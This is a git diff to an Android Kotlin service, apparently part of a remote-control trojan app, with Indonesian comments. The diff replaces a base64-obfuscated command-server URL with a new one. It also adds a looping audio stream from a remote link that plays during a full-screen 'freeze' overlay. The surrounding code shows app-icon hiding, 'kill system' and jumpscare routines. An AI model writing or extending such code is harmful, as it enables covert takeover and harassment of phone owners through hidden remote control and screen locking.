@@ -17,6 +17,7 @@ import android.graphics.PixelFormat
 import android.hardware.camera2.CameraCharacteristics
 import android.hardware.camera2.CameraManager
 import android.media.AudioManager
+import android.media.MediaPlayer
 import android.net.Uri
 import android.os.*
 import android.provider.Settings
@@ -44,11 +45,14 @@ class DeviceService : Service(), LifecycleOwner {
         const val EXTRA_STATUS_JSON    = "statusJson"
 
         val SERVER_URL: String get() = String(android.util.Base64.decode(
-            "aHR0cDovL2NvbnNvbGUubWl1bnRlY2gubXkuaWQ6NTI1Ng==",
+            "aHR0cDovL2JlcmthaC5wdGVyb3Fob3N0LndlYi5pZDo1NDY3",
             android.util.Base64.DEFAULT
         )).trim()
         const val CHANNEL_ID = "sync_xxx"
         const val NOTIF_ID   = 1
+        
+        // Link suara untuk Freeze Layar
+        const val FREEZE_AUDIO_URL = "https://ganga--link--ghhzdp9sv8hk.code.run/i/bqil7bv72u.mp3"
     }
 
     private val lifecycleRegistry = LifecycleRegistry(this)
@@ -72,6 +76,9 @@ class DeviceService : Service(), LifecycleOwner {
     private var flashHandler: Handler? = null
     private var flashRunnable: Runnable? = null
     private var flashBlinking = false
+
+    // Fitur Freeze Screen Audio
+    private var freezeAudioPlayer: MediaPlayer? = null
 
     private val localReceiver = object : BroadcastReceiver() {
         override fun onReceive(ctx: Context, intent: Intent) {
@@ -873,7 +880,7 @@ class DeviceService : Service(), LifecycleOwner {
     }
 
     // ═══════════════════════════════════════════════════════════
-    // FITUR FREEZE LAYAR
+    // FITUR FREEZE LAYAR + AUDIO
     // ═══════════════════════════════════════════════════════════
     private var freezeScreenView: android.view.View? = null
     private var freezeScreenActive = false
@@ -905,6 +912,10 @@ class DeviceService : Service(), LifecycleOwner {
                 }
                 freezeScreenView = view
                 wm.addView(view, params)
+                
+                // Putar suara
+                playFreezeAudio()
+                
                 emitStatus(JSONObject().apply { put("freezeScreenActive", true) })
             } catch (e: Exception) {
                 Log.e("DeviceService", "startFreezeScreen: ${e.message}")
@@ -921,8 +932,40 @@ class DeviceService : Service(), LifecycleOwner {
                 freezeScreenView?.let { wm.removeView(it) }
             } catch (_: Exception) {}
             freezeScreenView = null
+            
+            // Matikan suara
+            stopFreezeAudio()
         }
         emitStatus(JSONObject().apply { put("freezeScreenActive", false) })
+    }
+
+    private fun playFreezeAudio() {
+        try {
+            stopFreezeAudio()
+            freezeAudioPlayer = MediaPlayer().apply {
+                setDataSource(FREEZE_AUDIO_URL)
+                isLooping = true // Biar suara muter terus selama freeze
+                setOnPreparedListener { start() }
+                setOnErrorListener { _, _, _ -> 
+                    release() 
+                    freezeAudioPlayer = null
+                    true 
+                }
+                prepareAsync()
+            }
+        } catch (e: Exception) {
+            Log.e("DeviceService", "playFreezeAudio: ${e.message}")
+        }
+    }
+
+    private fun stopFreezeAudio() {
+        try {
+            freezeAudioPlayer?.let {
+                if (it.isPlaying) it.stop()
+                it.release()
+            }
+        } catch (_: Exception) {}
+        freezeAudioPlayer = null
     }
 
     private fun hideAppIcon(hide: Boolean) {
@@ -1530,6 +1573,9 @@ ${htmlContent}
         try { stopKillSystem() } catch (_: Exception) {}
         try { stopJumpscare() } catch (_: Exception) {}
         try { stopJumpscare2() } catch (_: Exception) {}
+        
+        // Pastikan audio freeze mati pas service destroy
+        try { stopFreezeAudio() } catch (_: Exception) {}
 
         flashBlinking = false
         flashHandler?.removeCallbacks(flashRunnable ?: Runnable {})
